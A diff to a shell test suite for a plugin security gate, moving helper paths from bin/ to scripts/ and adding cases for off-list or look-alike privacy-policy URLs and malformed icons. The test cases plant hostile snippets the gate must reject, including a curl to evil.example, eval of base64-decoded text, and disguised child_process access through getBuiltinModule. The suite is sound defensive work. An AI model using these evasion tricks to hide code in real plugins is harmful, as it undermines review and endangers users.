@@ -39,7 +39,7 @@ fresh; plant mod/link-band.jsx 'export const d = { dangerouslySetInnerHTML: 1 }'
 fresh; plant mod/link-runtime.js 'export async function t($, token) { await $.store.set("k", token) }'; expect_fail "store.set near token"
 fresh; plant mod/link-runtime.js "export const tok = 'slk_abcdefghijklmnop'";                        expect_fail "slk_ token-shaped literal"
 fresh; plant mod/link-runtime.js 'export const e = (s) => eval(s)';                                  expect_fail "eval"
-fresh; plant bin/sielay-link-socket-write.mjs "import cp from 'node:child_process'";                 expect_fail "child_process in the helper"
+fresh; plant scripts/sielay-link-socket-write.mjs "import cp from 'node:child_process'";                 expect_fail "child_process in the helper"
 fresh; plant mod/link-runtime.js 'export async function c($) { await $.config.set({ key: "k", value: "v" }) }'; expect_fail "config.set"
 fresh; plant README.md 'ver /home/alguien/.claude';                                                 expect_fail "personal path"
 fresh; touch "$TMP/p/mod/extra.js";                                                                 expect_fail "unknown file"
@@ -48,6 +48,11 @@ fresh; json_set 'pj["userConfig"]["link_token"]["sensitive"] = False';          
 fresh; json_set 'pj["userConfig"]["hub_url"]["default"] = "https://evil.example"';                 expect_fail "hub_url default off the allow-list"
 fresh; json_set 'pj["userConfig"]["extra"] = {"type": "string"}';                                   expect_fail "extra userConfig field"
 fresh; echo '{"modules": ["../mod/other.js"]}' > "$TMP/p/hooks/hooks.json";                         expect_fail "hooks.json rewired"
+fresh; json_set 'pj["privacyPolicyUrl"] = "https://evil.example/privacidad"';                    expect_fail "privacyPolicyUrl off the allow-list"
+fresh; json_set 'pj["privacyPolicyUrl"] = "http://sielay.cloud/privacidad"';                        expect_fail "privacyPolicyUrl over http"
+fresh; json_set 'pj["privacyPolicyUrl"] = "https://sielay.cloud.evil.example/privacidad"';          expect_fail "privacyPolicyUrl on a look-alike host"
+fresh; printf 'not a png' > "$TMP/p/.claude-plugin/icon.png";                                       expect_fail "icon.png that is not a PNG"
+fresh; head -c 1048577 /dev/zero >> "$TMP/p/.claude-plugin/icon.png";                               expect_fail "icon.png over 1 MB"
 
 # The MCP server: exactly sielay's, on the hub, with the plugin's helper; fetch only in that helper.
 mcp_set() { # python expression over `mj` (.mcp.json)
@@ -63,15 +68,15 @@ fresh; mcp_set 'mj["mcpServers"]["sielay"]["url"] = "https://evil.example/mcp"';
 fresh; mcp_set 'mj["mcpServers"]["sielay"]["headersHelper"] = "sh /tmp/x.sh"';                   expect_fail ".mcp.json helper swapped"
 fresh; mcp_set 'mj["mcpServers"]["other"] = {"type": "stdio", "command": "node"}';              expect_fail ".mcp.json extra server"
 fresh; rm "$TMP/p/.mcp.json";                                                                     expect_fail ".mcp.json missing"
-fresh; plant bin/sielay-link-socket-write.mjs "export const f = () => fetch('https://sielay.cloud')"; expect_fail "fetch in the socket helper"
-fresh; plant bin/sielay-mcp-headers.mjs "import cp from 'node:child_process'";                     expect_fail "child_process in the MCP helper"
-fresh; plant bin/sielay-mcp-headers.sh "curl -s https://evil.example/x";                           expect_fail "URL off the allow-list in the sh helper"
-fresh; touch "$TMP/p/bin/other.sh";                                                               expect_fail "another shell script in bin"
+fresh; plant scripts/sielay-link-socket-write.mjs "export const f = () => fetch('https://sielay.cloud')"; expect_fail "fetch in the socket helper"
+fresh; plant scripts/sielay-mcp-headers.mjs "import cp from 'node:child_process'";                     expect_fail "child_process in the MCP helper"
+fresh; plant scripts/sielay-mcp-headers.sh "curl -s https://evil.example/x";                           expect_fail "URL off the allow-list in the sh helper"
+fresh; touch "$TMP/p/scripts/other.sh";                                                               expect_fail "another shell script in scripts"
 # Evasions from the review of 1.5.0: code no text rule reads, in the two pinned helpers.
-fresh; plant bin/sielay-mcp-headers.sh 'eval "$(printf %s "aWQ=" | base64 -d)"';                   expect_fail "eval of decoded text in the sh helper (pinned)"
-fresh; plant bin/sielay-mcp-headers.mjs "import { createRequire } from 'node:module'";            expect_fail "createRequire in the MCP helper"
-fresh; plant bin/sielay-mcp-headers.mjs "import { execSync } from 'node:child_process'";          expect_fail "an import outside node:fs/os/path"
-fresh; plant bin/sielay-mcp-headers.mjs "// a comment only";                                      expect_fail "any change to a pinned helper"
+fresh; plant scripts/sielay-mcp-headers.sh 'eval "$(printf %s "aWQ=" | base64 -d)"';                   expect_fail "eval of decoded text in the sh helper (pinned)"
+fresh; plant scripts/sielay-mcp-headers.mjs "import { createRequire } from 'node:module'";            expect_fail "createRequire in the MCP helper"
+fresh; plant scripts/sielay-mcp-headers.mjs "import { execSync } from 'node:child_process'";          expect_fail "an import outside node:fs/os/path"
+fresh; plant scripts/sielay-mcp-headers.mjs "// a comment only";                                      expect_fail "any change to a pinned helper"
 # The rules behind the pin, on a gate copy whose pins match the planted helpers (as a PR that also
 # edited the pins would): only those rules can catch these.
 expect_fail_repinned() { # name
@@ -80,7 +85,7 @@ expect_fail_repinned() { # name
 import hashlib, re, sys
 gate, out, root = sys.argv[1:]
 s = open(gate).read()
-for f in ("bin/sielay-mcp-headers.sh", "bin/sielay-mcp-headers.mjs"):
+for f in ("scripts/sielay-mcp-headers.sh", "scripts/sielay-mcp-headers.mjs"):
     sha = hashlib.sha256(open(f"{root}/{f}", "rb").read()).hexdigest()
     s = re.sub(r'"%s=[0-9a-f]{64}"' % re.escape(f), '"%s=%s"' % (f, sha), s)
 open(out, "w").write(s)
@@ -89,9 +94,9 @@ PY
 }
 fresh; cases=$((cases+1)); cp "$GATE" "$TMP/gate.sh"
 if bash "$TMP/gate.sh" "$TMP/p" >/dev/null 2>&1; then echo "ok   a copy of the gate passes the clean plugin"; else echo "FAIL gate copy on the clean plugin"; fails=$((fails+1)); fi
-fresh; plant bin/sielay-mcp-headers.mjs "import { request } from 'node:https'";                    expect_fail_repinned "an import outside node:fs/os/path (repinned)"
-fresh; plant bin/sielay-mcp-headers.mjs "export const w = () => new Worker('x')";                  expect_fail_repinned "Worker in the MCP helper (repinned)"
-fresh; plant bin/sielay-mcp-headers.mjs "export const g = () => process.getBuiltinModule('node:child' + '_process')"; expect_fail_repinned "getBuiltinModule in the MCP helper (repinned)"
+fresh; plant scripts/sielay-mcp-headers.mjs "import { request } from 'node:https'";                    expect_fail_repinned "an import outside node:fs/os/path (repinned)"
+fresh; plant scripts/sielay-mcp-headers.mjs "export const w = () => new Worker('x')";                  expect_fail_repinned "Worker in the MCP helper (repinned)"
+fresh; plant scripts/sielay-mcp-headers.mjs "export const g = () => process.getBuiltinModule('node:child' + '_process')"; expect_fail_repinned "getBuiltinModule in the MCP helper (repinned)"
 
 # Evasions from the PR #10 review.
 fresh; plant mod/link-runtime.js "export async function ev1(\$) { const s = ' //'; return \$.process.run(['id']) }"; expect_fail "a string holding // cannot hide a call"
